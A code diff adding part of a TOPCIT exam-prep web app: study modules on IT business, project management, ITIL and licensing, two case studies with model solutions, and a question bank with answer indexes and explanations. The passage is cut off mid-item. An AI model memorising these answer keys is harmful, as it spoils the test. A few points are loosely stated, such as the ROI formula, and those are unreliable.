+                  <li><strong>Data Privacy Principles:</strong> Purpose limitation, data minimization, consent, right to erasure, pseudonymization/anonymization.</li>
+                </ul>
+              </div>
+            </div>
+          </div>
+        `
+      },
+
+      // -------------------- DOMAIN 4: IT BUSINESS & MANAGEMENT --------------------
+      {
+        id: "BIZ-1",
+        domain: "BIZ",
+        domainName: "Domain 4: IT Business & Management",
+        title: "4.1 IT Strategy, Enterprise Systems (ERP/CRM/SCM) & Cloud Models",
+        subtitle: "SWOT, Porter's Five Forces, Value Chain, BPR & IaaS/PaaS/SaaS Shared Responsibility",
+        tags: ["ERP", "CRM", "SCM", "Cloud", "IaaS", "PaaS", "SaaS", "SWOT", "Porter", "BPR"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-amber-600 dark:text-amber-400 mb-1">Enterprise Information Systems</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>ERP (Enterprise Resource Planning):</strong> Integrates core internal processes (Finance, HR, Manufacturing) into a single database.</li>
+                  <li><strong>SCM (Supply Chain Management):</strong> Optimizes end-to-end flow from raw suppliers to end consumers (reduces Bullwhip Effect).</li>
+                  <li><strong>CRM (Customer Relationship Management):</strong> Manages customer lifecycle, retention, and sales pipelines.</li>
+                  <li><strong>BPR (Business Process Reengineering):</strong> Radical redesign of core business processes for dramatic performance gains.</li>
+                </ul>
+              </div>
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-blue-600 dark:text-blue-400 mb-1">Cloud Service Models</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>IaaS (Infrastructure):</strong> Provider manages physical servers/network/hypervisor; Customer manages OS, runtime, app, data (e.g., AWS EC2).</li>
+                  <li><strong>PaaS (Platform):</strong> Provider manages OS & runtime; Customer deploys code & data (e.g., Vercel, Heroku, App Engine).</li>
+                  <li><strong>SaaS (Software):</strong> Provider manages full stack; Customer uses software via browser (e.g., Salesforce, Google Workspace).</li>
+                </ul>
+              </div>
+            </div>
+          </div>
+        `
+      },
+      {
+        id: "BIZ-2",
+        domain: "BIZ",
+        domainName: "Domain 4: IT Business & Management",
+        title: "4.2 IT Project Management: WBS, CPM/PERT & Earned Value Management",
+        subtitle: "Critical Path Calculation, Float/Slack & CPI/SPI Performance Formulas",
+        tags: ["PMBOK", "WBS", "CPM", "PERT", "Critical Path", "EVM", "CPI", "SPI", "Earned Value"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <p><strong>Critical Path Method (CPM):</strong> The <strong>longest duration path</strong> through a project network diagram, which determines the <strong>shortest possible project completion time</strong>. Activities on the Critical Path have <code>Total Float (Slack) = 0</code>.</p>
+            <div class="p-4 rounded-xl bg-slate-900 text-slate-100 font-mono text-xs space-y-1.5">
+              <div class="text-amber-400 font-bold">// Earned Value Management (EVM) Essential TOPCIT Formulas</div>
+              <div>• PV (Planned Value) = Budgeted cost of work scheduled</div>
+              <div>• EV (Earned Value)  = Budgeted cost of work actually performed</div>
+              <div>• AC (Actual Cost)   = Actual cost incurred</div>
+              <div>• Cost Variance (CV)     = EV - AC   (&gt; 0 is Under Budget / Good)</div>
+              <div>• Schedule Variance (SV) = EV - PV   (&gt; 0 is Ahead of Schedule / Good)</div>
+              <div>• Cost Performance Index (CPI)     = EV / AC  (&gt; 1.0 is Under Budget)</div>
+              <div>• Schedule Performance Index (SPI) = EV / PV  (&gt; 1.0 is Ahead of Schedule)</div>
+              <div>• PERT Expected Duration (Te)      = (Optimistic + 4×MostLikely + Pessimistic) / 6</div>
+            </div>
+            <div class="p-3.5 rounded-xl bg-amber-50 dark:bg-amber-950/40 border border-amber-200 dark:border-amber-800/70 text-amber-900 dark:text-amber-200 text-xs">
+              <strong>TOPCIT Trap Alert:</strong> Remember <strong>EV is always first</strong> in subtraction (<code>EV - AC</code>, <code>EV - PV</code>) and always the <strong>numerator</strong> in division (<code>EV / AC</code>, <code>EV / PV</code>)! If <code>CPI = 0.80</code>, you are getting only $0.80 of value per $1.00 spent (over budget).
+            </div>
+          </div>
+        `
+      },
+      {
+        id: "BIZ-3",
+        domain: "BIZ",
+        domainName: "Domain 4: IT Business & Management",
+        title: "4.3 IT Service Management (ITIL v4) & IT Governance (COBIT)",
+        subtitle: "Incident vs Problem Management, Change Enablement, SLA & IT Audit",
+        tags: ["ITIL", "Incident", "Problem", "Change Management", "SLA", "COBIT", "IT Governance"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-amber-600 dark:text-amber-400 mb-1">ITIL v4 Core Practices</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>Incident Management:</strong> Goal is to <em>restore normal service operation as quickly as possible</em> (minimizing business impact, even via a temporary workaround).</li>
+                  <li><strong>Problem Management:</strong> Goal is to identify the <em>root cause</em> of one or more incidents and prevent recurrence (creates Known Error records).</li>
+                  <li><strong>Change Enablement:</strong> Assesses risk and authorizes changes via CAB (Change Advisory Board) to minimize service disruption.</li>
+                </ul>
+              </div>
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-blue-600 dark:text-blue-400 mb-1">SLA & IT Governance</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>SLA (Service Level Agreement):</strong> Formal contract defining measurable targets (e.g., 99.9% uptime, response time) between provider and customer.</li>
+                  <li><strong>COBIT:</strong> Framework for IT Governance & Management ensuring IT aligns with enterprise business goals and regulatory compliance.</li>
+                </ul>
+              </div>
+            </div>
+          </div>
+        `
+      },
+      {
+        id: "BIZ-4",
+        domain: "BIZ",
+        domainName: "Domain 4: IT Business & Management",
+        title: "4.4 IT Economics, Financial Valuation & Open-Source Licensing",
+        subtitle: "ROI, NPV, Payback Period, TCO & Permissive (MIT/Apache) vs Copyleft (GPL/AGPL) Licenses",
+        tags: ["ROI", "NPV", "TCO", "Open Source", "MIT", "GPL", "Apache", "License", "Copyright"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-emerald-600 dark:text-emerald-400 mb-1">IT Investment Valuation</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>ROI:</strong> <code>((Net Profit - Investment Cost) / Investment Cost) × 100%</code></li>
+                  <li><strong>NPV (Net Present Value):</strong> Sum of discounted future cash flows minus initial investment. Accept project if <code>NPV &gt; 0</code>.</li>
+                  <li><strong>TCO (Total Cost of Ownership):</strong> Direct acquisition costs + indirect operational, training, maintenance, and downtime costs.</li>
+                </ul>
+              </div>
+              <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/60 border border-slate-200 dark:border-slate-700">
+                <h4 class="font-bold text-purple-600 dark:text-purple-400 mb-1">Open-Source Software Licenses</h4>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>MIT & BSD (Permissive):</strong> Allows commercial use, modification, and proprietary closed-source distribution as long as copyright notice is kept.</li>
+                  <li><strong>Apache 2.0 (Permissive):</strong> Like MIT, plus an explicit <strong>patent grant</strong> and requirement to state changes.</li>
+                  <li><strong>GPL / AGPL (Strong Copyleft):</strong> Derivative works <em>must</em> also be released under GPL with source code disclosed (AGPL closes the SaaS/network loophole).</li>
+                </ul>
+              </div>
+            </div>
+          </div>
+        `
+      },
+
+      // -------------------- DOMAIN 5: INTEGRATIVE & PRACTICAL CASE SCENARIOS --------------------
+      {
+        id: "INT-1",
+        domain: "INT",
+        domainName: "Domain 5: Integrative & Practical Case Scenarios",
+        title: "5.1 Integrative Case Study A: E-Commerce Performance, SQL & Concurrency",
+        subtitle: "Hands-On TOPCIT Constructed-Response Practice (Database + Backend + Architecture)",
+        tags: ["Case Study", "SQL Debugging", "Race Condition", "Overselling", "Locking", "Indexing"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="p-4 rounded-xl bg-slate-100 dark:bg-slate-800/80 border border-slate-200 dark:border-slate-700">
+              <span class="text-xs font-bold uppercase tracking-wider text-emerald-600 dark:text-emerald-400">Scenario Problem</span>
+              <p class="mt-1 text-xs sm:text-sm">
+                During a flash sale, an e-commerce platform experiences two critical bugs:
+                (1) When <code>stock = 1</code>, two concurrent checkout requests both read <code>stock = 1</code> and succeed, causing <code>stock = -1</code> (overselling).
+                (2) The order history query <code>SELECT * FROM orders WHERE DATE(order_date) = '2026-12-08'</code> takes 9 seconds despite an index on <code>order_date</code>.
+              </p>
+            </div>
+            <details class="group rounded-xl border border-emerald-200 dark:border-emerald-800/60 bg-emerald-50/50 dark:bg-emerald-950/20 p-4">
+              <summary class="cursor-pointer font-bold text-xs uppercase tracking-wider text-emerald-700 dark:text-emerald-300 flex items-center justify-between">
+                <span><i class="fa-solid fa-key mr-1.5"></i> Click to Reveal TOPCIT Model Solution & Rubric</span>
+                <i class="fa-solid fa-chevron-down group-open:rotate-180 transition-transform"></i>
+              </summary>
+              <div class="mt-3 pt-3 border-t border-emerald-200/60 dark:border-emerald-800/40 text-xs space-y-2">
+                <p><strong>1. Solving Overselling (Concurrency Control):</strong> This is a <em>Lost Update / Race Condition</em>. Fix using:</p>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li><strong>Pessimistic Locking:</strong> <code>SELECT stock FROM products WHERE id = 101 FOR UPDATE;</code> inside a transaction.</li>
+                  <li><strong>Atomic Conditional Update:</strong> <code>UPDATE products SET stock = stock - 1 WHERE id = 101 AND stock &gt; 0;</code> (check affected rows == 1).</li>
+                </ul>
+                <p><strong>2. Solving Slow Query (Index Suppression):</strong> Wrapping indexed column <code>order_date</code> in <code>DATE()</code> forces a Full Table Scan. Rewrite as a range query (SARGable):</p>
+                <pre class="p-2.5 rounded-lg bg-slate-900 text-emerald-300 font-mono overflow-x-auto">SELECT order_id, user_id, total_amount FROM orders
+WHERE order_date &gt;= '2026-12-08 00:00:00' AND order_date &lt; '2026-12-09 00:00:00';</pre>
+              </div>
+            </details>
+          </div>
+        `
+      },
+      {
+        id: "INT-2",
+        domain: "INT",
+        domainName: "Domain 5: Integrative & Practical Case Scenarios",
+        title: "5.2 Integrative Case Study B: Incident Response, Security & ITIL Governance",
+        subtitle: "Cross-Domain Security Breach Triage, Root Cause Analysis & SLA Recovery",
+        tags: ["Case Study", "Incident Response", "JWT", "XSS", "ITIL", "RPO", "RTO"],
+        contentHTML: `
+          <div class="space-y-4 text-sm leading-relaxed">
+            <div class="p-4 rounded-xl bg-slate-100 dark:bg-slate-800/80 border border-slate-200 dark:border-slate-700">
+              <span class="text-xs font-bold uppercase tracking-wider text-emerald-600 dark:text-emerald-400">Scenario Problem</span>
+              <p class="mt-1 text-xs sm:text-sm">
+                A FinTech web app stores user JWT access tokens in <code>localStorage</code>. An attacker injects a script into the user profile bio field, stealing active JWTs and draining accounts. Additionally, the operations team keeps patching individual user balances manually without fixing the vulnerable endpoint.
+              </p>
+            </div>
+            <details class="group rounded-xl border border-emerald-200 dark:border-emerald-800/60 bg-emerald-50/50 dark:bg-emerald-950/20 p-4">
+              <summary class="cursor-pointer font-bold text-xs uppercase tracking-wider text-emerald-700 dark:text-emerald-300 flex items-center justify-between">
+                <span><i class="fa-solid fa-key mr-1.5"></i> Click to Reveal TOPCIT Model Solution & Rubric</span>
+                <i class="fa-solid fa-chevron-down group-open:rotate-180 transition-transform"></i>
+              </summary>
+              <div class="mt-3 pt-3 border-t border-emerald-200/60 dark:border-emerald-800/40 text-xs space-y-2">
+                <p><strong>1. Vulnerability Identification:</strong> <strong>Stored XSS (Cross-Site Scripting)</strong> combined with insecure token storage (<code>localStorage</code> is accessible via JS <code>document</code>/<code>window</code>).</p>
+                <p><strong>2. Technical Remediation:</strong></p>
+                <ul class="list-disc pl-4 space-y-1">
+                  <li>HTML-encode/sanitize user bio inputs and enforce a strict <strong>Content Security Policy (CSP)</strong>.</li>
+                  <li>Move JWTs from <code>localStorage</code> into <strong><code>HttpOnly; Secure; SameSite=Strict</code></strong> cookies so JavaScript cannot read them, and shorten token TTL with refresh token rotation.</li>
+                </ul>
+                <p><strong>3. ITIL Service Management Diagnosis:</strong> The ops team is only performing <em>Incident Management</em> (temporary fixes) and neglecting <strong>Problem Management</strong> (root-cause eradication) and <strong>Change Enablement</strong>.</p>
+              </div>
+            </details>
+          </div>
+        `
+      }
+    ];
+
+    /* ============================================================================
+       2. COMPREHENSIVE TOPCIT 2026 QUESTION BANK (35 High-Yield Questions)
+       Every option has a dedicated misconception/why-wrong analysis (`whyWrong`)
+       plus `explanation` and `moduleId` linking straight to the reviewer section!
+    ============================================================================ */
+    const QUESTION_BANK = [
+      // ---------------- DOMAIN 1: SOFTWARE DEVELOPMENT (8 Questions) ----------------
+      {
+        id: "Q-SD-1",
+        domain: "SD",
+        domainLabel: "Software Development",
+        moduleId: "SD-1",
+        difficulty: "Medium",
+        question: "During a Scrum Sprint, a key stakeholder asks a developer directly to add a new reporting filter into the current active Sprint. According to Scrum principles, what is the MOST appropriate action?",
+        options: [
+          "The developer should immediately add the feature so the stakeholder stays satisfied.",
+          "The Scrum Master should rewrite the Sprint Backlog and assign the task to the developer.",
+          "The request should be routed to the Product Owner to prioritize in the Product Backlog for a future Sprint.",
+          "The team should extend the current Sprint duration by 3 days to accommodate the scope change."
+        ],
+        correctIndex: 2,
+        whyWrong: [
+          "Adding unvetted work mid-Sprint violates Sprint scope protection and disrupts the team's Sprint Goal commitment.",
+          "The Scrum Master is a servant-leader/coach, NOT a manager who owns the backlog or assigns tasks to developers.",
+          "",
+          "Scrum Sprints are strictly time-boxed; extending a Sprint's length destroys velocity predictability and cadence."
+        ],
+        explanation: "In Scrum, the Product Owner is the sole person responsible for managing and prioritizing the Product Backlog. New requirements are added to the Product Backlog and evaluated for upcoming Sprints."
+      },
+      {
+        id: "Q-SD-2",
+        domain: "SD",
+        domainLabel: "Software Development",
+        moduleId: "SD-2",
+        difficulty: "Medium",
+        question: "In a UML Class Diagram modeling an e-commerce system, an 'Order' consists of multiple 'OrderItem' objects. If an 'Order' is deleted from the system, all of its 'OrderItem' objects must also be automatically deleted. Which UML relationship represents this?",
+        options: [
+          "Aggregation (hollow diamond ◇)",
+          "Composition (filled diamond ◆)",
+          "Dependency (dashed arrow --->)",
+          "Realization (dashed line with hollow triangle)"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "Aggregation (hollow diamond) represents a weak 'has-a' relationship where child objects can exist independently even if the parent is destroyed.",
+          "",
+          "Dependency indicates a temporary usage relationship (e.g., passing an object as a method parameter), not structural ownership.",
+          "Realization represents a class implementing an interface contract, not a whole-part object hierarchy."
+        ],
+        explanation: "Composition (filled diamond ◆) denotes strong lifecycle ownership: the part (OrderItem) cannot exist without the whole (Order), so deleting the parent cascades deletion to its parts."
+      },
+      {
+        id: "Q-SD-3",
+        domain: "SD",
+        domainLabel: "Software Development",
+        moduleId: "SD-2",
+        difficulty: "Medium",
+        question: "A payment gateway module must support Credit Card, Bank Transfer, and Crypto payments, allowing the checkout service to switch payment algorithms dynamically at runtime without modifying the checkout class. Which GoF design pattern fits best?",
+        options: [
+          "Singleton Pattern",
+          "Observer Pattern",
+          "Strategy Pattern",
+          "Adapter Pattern"
+        ],
+        correctIndex: 2,
+        whyWrong: [
+          "Singleton restricts instantiation of a class to a single global object; it does not encapsulate interchangeable algorithms.",
+          "Observer notifies multiple subscribers of state changes (publish/subscribe), rather than encapsulating selectable algorithms.",
+          "",
+          "Adapter wraps an incompatible third-party interface to match an expected interface, rather than switching behavioral algorithms at runtime."
+        ],
+        explanation: "The Strategy Pattern defines a family of interchangeable algorithms (payment strategies), encapsulates each one, and lets the client swap them dynamically at runtime via composition."
+      },
+      {
+        id: "Q-SD-4",
+        domain: "SD",
+        domainLabel: "Software Development",
+        moduleId: "SD-3",
+        difficulty: "Hard",
+        question: "Which sorting algorithm guarantees O(n log n) worst-case time complexity AND preserves the relative order of equal elements (stability), at the cost of O(n) auxiliary memory?",
+        options: [
+          "Quick Sort",
+          "Heap Sort",
+          "Merge Sort",
+          "Selection Sort"
+        ],
+        correctIndex: 2,
+        whyWrong: [
+          "Quick Sort has an O(n²) worst-case time complexity (e.g., poor pivot selection on sorted arrays) and is not inherently stable.",
+          "Heap Sort achieves O(n log n) worst-case time with O(1) space, but it is an unstable sorting algorithm.",
+          "",
+          "Selection Sort runs in O(n²) time in all cases and is unstable."
+        ],
+        explanation: "Merge Sort recursively splits the array in half and merges sorted subarrays in O(n log n) worst-case time while preserving element stability using O(n) extra space."
+      },
+      {
+        id: "Q-SD-5",
+        domain: "SD",
+        domainLabel: "Software Development",
+        moduleId: "SD-3",
+        difficulty: "Medium",
+        question: "You need to find the shortest path (minimum number of hops) between two users in an unweighted social network graph. Which traversal algorithm and data structure should you use?",
+        options: [
+          "Depth-First Search (DFS) using a Stack",
+          "Breadth-First Search (BFS) using a Queue",
+          "Binary Search Tree In-Order Traversal",
+          "Kruskal's Algorithm using Union-Find"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "DFS explores as deep as possible along one branch using a Stack and does NOT guarantee finding the shortest hop path first.",
+          "",
+          "In-order traversal applies to Binary Search Trees to visit nodes in sorted order, not general graph shortest paths.",
+          "Kruskal's Algorithm builds a Minimum Spanning Tree (MST) connecting all vertices with minimum total edge weight, not a single-pair shortest path."
+        ],
+        explanation: "Breadth-First Search (BFS) explores nodes level-by-level using a FIFO Queue, guaranteeing that the first time the target node is reached, it is via the minimum number of edges."
+      },
+      {
+        id: "Q-SD-6",
+        domain: "SD",
+        domainLabel: "Software Development",
+        moduleId: "SD-4",
+        difficulty: "Medium",
+        question: "A user sends a valid JWT authentication token to an API endpoint `/api/admin/users`, but their role is `CUSTOMER` instead of `ADMIN`. Which HTTP status code should the REST API return?",
+        options: [
+          "400 Bad Request",
+          "401 Unauthorized",
+          "403 Forbidden",
+          "404 Not Found"
+        ],
+        correctIndex: 2,
+        whyWrong: [
+          "400 Bad Request indicates malformed request syntax or invalid validation payload, not an access permission denial.",
+          "401 Unauthorized means the client failed authentication (missing or invalid credentials). Here, the user's identity was already verified.",
+          "",
+          "404 Not Found means the endpoint URI does not exist (though occasionally used to hide resources, 403 is the standard HTTP authorization denial code)."
+        ],
+        explanation: "401 means 'Unauthenticated' (who are you?), whereas 403 Forbidden means 'Authenticated, but not authorized' (we know who you are, and you lack permission)."
+      },
+      {
+        id: "Q-SD-7",
+        domain: "SD",
+        domainLabel: "Software Development",
+        moduleId: "SD-4",
+        difficulty: "Hard",
+        question: "Consider the code snippet: `if (age >= 18 && hasLicense) { grantAccess(); }`. What is the MINIMUM number of test cases required to achieve 100% Branch (Decision) Coverage?",
+        options: [
+          "1 test case",
+          "2 test cases",
+          "3 test cases",
+          "4 test cases"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "1 test case can only evaluate the `if` condition to either True OR False, leaving the other branch untested (50% branch coverage).",
+          "",
+          "3 test cases would be needed for Condition/Decision or MC/DC coverage of two boolean sub-conditions, not basic Branch Coverage.",
+          "4 test cases represent Full Multiple Condition Coverage (all 2² truth combinations), which exceeds basic Branch Coverage."
+        ],
+        explanation: "Branch (Decision) Coverage requires every decision outcome (True branch and False branch) to execute at least once. One True case (e.g., age=20, hasLicense=true) and one False case (e.g., age=15, hasLicense=false) achieve 100% branch coverage."
+      },
+      {
+        id: "Q-SD-8",
+        domain: "SD",
+        domainLabel: "Software Development",
+        moduleId: "SD-4",
+        difficulty: "Medium",
+        question: "In software architecture design, which combination of Coupling and Cohesion represents the highest quality and maintainability?",
+        options: [
+          "Tight (High) Coupling and Low Cohesion",
+          "Loose (Low) Coupling and High Cohesion",
+          "Content Coupling and Coincidental Cohesion",
+          "Common Coupling and Temporal Cohesion"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "High coupling makes modules fragile to changes in other modules, while low cohesion means a module does unrelated tasks.",
+          "",
+          "Content coupling (modifying internal data of another module) and Coincidental cohesion are the worst forms of coupling and cohesion.",
+          "Common coupling (sharing global mutable variables) causes side-effect bugs and is strongly discouraged."
+        ],
+        explanation: "Good modular software maximizes internal focus within each module (High Cohesion) while minimizing dependencies between separate modules (Low/Loose Coupling)."
+      },
+
+      // ---------------- DOMAIN 2: DATABASE & DATA SCIENCE (8 Questions) ----------------
+      {
+        id: "Q-DB-1",
+        domain: "DB",
+        domainLabel: "Database & Data Science",
+        moduleId: "DB-1",
+        difficulty: "Medium",
+        question: "A table `Enrollment(StudentID, CourseID, StudentName, Grade)` has a composite primary key `(StudentID, CourseID)`. Notice that `StudentName` depends ONLY on `StudentID`. Which normal form does this table violate, and what anomaly occurs?",
+        options: [
+          "Violates 1NF due to non-atomic attribute values",
+          "Violates 2NF due to partial functional dependency",
+          "Violates 3NF due to transitive dependency",
+          "Violates BCNF because StudentID is a super key"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "All attributes (`StudentID`, `CourseID`, `StudentName`, `Grade`) hold single atomic values, so 1NF is satisfied.",
+          "",
+          "Transitive dependency occurs when a non-prime attribute determines another non-prime attribute (A → B → C), whereas here `StudentID` is part of the Primary Key.",
+          "BCNF deals with determinants of candidate key attributes; here the direct issue is a partial dependency on a composite primary key (2NF)."
+        ],
+        explanation: "Because `StudentName` depends on only a proper subset (`StudentID`) of the composite primary key `(StudentID, CourseID)`, it is a Partial Dependency, violating Second Normal Form (2NF)."
+      },
+      {
+        id: "Q-DB-2",
+        domain: "DB",
+        domainLabel: "Database & Data Science",
+        moduleId: "DB-1",
+        difficulty: "Medium",
+        question: "A table `Employee(EmpID, EmpName, DeptID, DeptLocation)` has `EmpID` as Primary Key. `EmpID → DeptID` and `DeptID → DeptLocation`. Which normal form must be applied to eliminate the resulting update anomaly?",
+        options: [
+          "First Normal Form (1NF)",
+          "Second Normal Form (2NF)",
+          "Third Normal Form (3NF)",
+          "Fourth Normal Form (4NF)"
+        ],
+        correctIndex: 2,
+        whyWrong: [
+          "1NF only removes repeating groups and multi-valued attributes.",
+          "Since `EmpID` is a single-column primary key, no partial dependencies exist, so the table is already in 2NF.",
+          "",
+          "4NF addresses multi-valued dependencies (MVDs), not transitive functional dependencies."
+        ],
+        explanation: "`EmpID → DeptID → DeptLocation` is a Transitive Dependency (a non-key attribute `DeptID` determines another non-key attribute `DeptLocation`). Decomposing into `Employee` and `Department` achieves 3NF."
+      },
+      {
+        id: "Q-DB-3",
+        domain: "DB",
+        domainLabel: "Database & Data Science",
+        moduleId: "DB-2",
+        difficulty: "Hard",
+        question: "Consider the SQL query:\n`SELECT dept_id, COUNT(*) FROM employees WHERE salary > 50000 GROUP BY dept_id HAVING COUNT(*) >= 3;`\nIn what logical order does the SQL engine evaluate these clauses?",
+        options: [
+          "SELECT → FROM → WHERE → GROUP BY → HAVING",
+          "FROM → WHERE → GROUP BY → HAVING → SELECT",
+          "FROM → GROUP BY → HAVING → WHERE → SELECT",
+          "WHERE → FROM → GROUP BY → SELECT → HAVING"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "Although `SELECT` is written first in SQL syntax, it is evaluated AFTER filtering and grouping so aggregate functions like `COUNT(*)` exist.",
+          "",
+          "`WHERE` filters individual rows BEFORE `GROUP BY` creates groups; `HAVING` filters groups AFTER `GROUP BY`.",
+          "`FROM` must identify the source table before `WHERE` can filter rows from it."
+        ],
+        explanation: "SQL logical execution always begins with `FROM` (source tables), filters rows with `WHERE`, aggregates groups with `GROUP BY`, filters groups with `HAVING`, and finally projects columns in `SELECT`."
+      },
+      {
+        id: "Q-DB-4",
+        domain: "DB",
+        domainLabel: "Database & Data Science",
+        moduleId: "DB-2",
+        difficulty: "Medium",
+        question: "Which statement accurately compares `DELETE`, `TRUNCATE`, and `DROP` in standard relational database management systems?",
+        options: [
+          "`DELETE` is a DDL command that cannot be rolled back.",
+          "`TRUNCATE` is a DML command that fires `ON DELETE` row-level triggers.",
+          "`TRUNCATE` is a DDL command that deallocates table data pages rapidly without logging individual row deletions, while keeping the table structure.",
+          "`DROP` removes all rows from a table while preserving its indexes and constraints."
+        ],
+        correctIndex: 2,
+        whyWrong: [
+          "`DELETE` is a DML command, logs each row deletion, and can be rolled back within a transaction.",
+          "`TRUNCATE` is a DDL command and bypasses row-level `ON DELETE` triggers for high speed.",
+          "",
+          "`DROP` completely deletes the table schema, data, indexes, and constraints from the database catalog."
+        ],
+        explanation: "`TRUNCATE` is a DDL operation that resets the table by deallocating data pages (much faster than `DELETE`), preserves the empty table definition, and auto-commits in most RDBMS."
+      },
+      {
+        id: "Q-DB-5",
+        domain: "DB",
+        domainLabel: "Database & Data Science",
+        moduleId: "DB-3",
+        difficulty: "Hard",
+        question: "Transaction T1 reads a row (`balance = 500`). Before T1 commits, Transaction T2 updates `balance = 800` and commits. When T1 re-reads the same row within the same transaction, it sees `800` instead of `500`. What concurrency anomaly occurred?",
+        options: [
+          "Dirty Read",
+          "Non-Repeatable Read",
+          "Phantom Read",
+          "Deadlock"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "A Dirty Read occurs when T1 reads UNCOMMITTED changes made by T2 (which might later roll back). Here, T2 had already committed.",
+          "",
+          "A Phantom Read occurs when a re-executed range query (`WHERE ...`) returns newly INSERTED or DELETED rows, rather than an updated value in the same row.",
+          "A Deadlock occurs when two or more transactions block each other cyclically waiting for locks, not when a read returns an updated value."
+        ],
+        explanation: "A Non-Repeatable Read occurs when a transaction reads the same row twice and gets different values because another transaction modified and committed that row in between."
+      },
+      {
+        id: "Q-DB-6",
+        domain: "DB",
+        domainLabel: "Database & Data Science",
+        moduleId: "DB-3",
+        difficulty: "Medium",
+        question: "Which ACID property is primarily guaranteed by Write-Ahead Logging (WAL) and database backup/redo mechanisms after a sudden power failure?",
+        options: [
+          "Atomicity",
+          "Consistency",
+          "Isolation",
+          "Durability"
+        ],
+        correctIndex: 3,
+        whyWrong: [
+          "Atomicity ensures 'all-or-nothing' execution (via UNDO logs on abort), whereas surviving a crash after COMMIT is Durability.",
+          "Consistency ensures transactions move the database from one valid constraint-satisfying state to another.",
+          "Isolation prevents concurrent transactions from interfering with each other (via locking or MVCC).",
+          ""
+        ],
+        explanation: "Durability guarantees that once a transaction has committed, its changes persist permanently even in the event of a system crash or power loss, enforced via WAL REDO recovery."
+      },
+      {
+        id: "Q-DB-7",
+        domain: "DB",
+        domainLabel: "Database & Data Science",
+        moduleId: "DB-4",
+        difficulty: "Medium",
+        question: "According to the CAP Theorem, if a distributed NoSQL database experiences a network partition (P) between two data centers and chooses to remain available (A) to accept writes on both sides without blocking, which guarantee must it sacrifice?",
+        options: [
+          "Partition Tolerance",
+          "Availability",
+          "Strong Consistency",
+          "Durability"
+        ],
+        correctIndex: 2,
+        whyWrong: [
+          "Network partitions (P) are inevitable in distributed systems, so distributed databases must choose between CP and AP.",
+          "The scenario explicitly states the system chooses to remain Available (A).",
+          "",
+          "Durability is an ACID property regarding disk persistence, not one of the three CAP theorem vertices."
+        ],
+        explanation: "Under CAP Theorem, during a network partition (P), a system must choose either Strong Consistency (CP, rejecting writes until synced) or High Availability (AP, accepting writes with eventual consistency)."
+      },
+      {
+        id: "Q-DB-8",
+        domain: "DB",
+        domainLabel: "Database & Data Science",
+        moduleId: "DB-4",
+        difficulty: "Medium",
+        question: "A fraud-detection machine learning model flags 100 transactions as fraudulent. Upon audit, 80 of them were actually fraudulent, and 20 were legitimate. However, there were 100 actual fraudulent transactions in total in the dataset. What is the model's Precision?",
+        options: [
+          "0.50 (50%)",
+          "0.80 (80%)",
+          "0.89 (89%)",
+          "0.20 (20%)"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "0.50 is not right; 80/100 actual frauds would be 80% Recall as well, not 50%.",
+          "",
+          "0.89 would be the F1 score if Precision were 0.80 and Recall were 1.00, which is not the case here.",
+          "0.20 (20/100) is the False Discovery Rate (FP / (TP + FP)), not Precision."
+        ],
+        explanation: "Precision = TP / (TP + FP) = 80 / (80 + 20) = 80 / 100 = 0.80 (80%). It measures how accurate positive predictions are."
+      },
+
+      // ---------------- DOMAIN 3: NETWORK & INFORMATION SECURITY (8 Questions) ----------------
+      {
+        id: "Q-SEC-1",
+        domain: "SEC",
+        domainLabel: "Network & Security",
+        moduleId: "SEC-1",
+        difficulty: "Hard",
+        question: "A network engineer is assigned the CIDR block `192.168.10.0/26`. How many USABLE host IP addresses are available in this subnet, and what is its subnet mask?",
+        options: [
+          "64 usable hosts; 255.255.255.192",
+          "62 usable hosts; 255.255.255.192",
+          "30 usable hosts; 255.255.255.224",
+          "62 usable hosts; 255.255.255.128"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "64 is the TOTAL number of IP addresses (2⁶ = 64), but 2 addresses (Network ID `.0` and Broadcast `.63`) cannot be assigned to hosts.",
+          "",
+          "30 usable hosts corresponds to a `/27` prefix (2⁵ - 2 = 30) with mask `255.255.255.224`.",
+          "`255.255.255.128` is a `/25` subnet mask (126 usable hosts), not `/26`."
+        ],
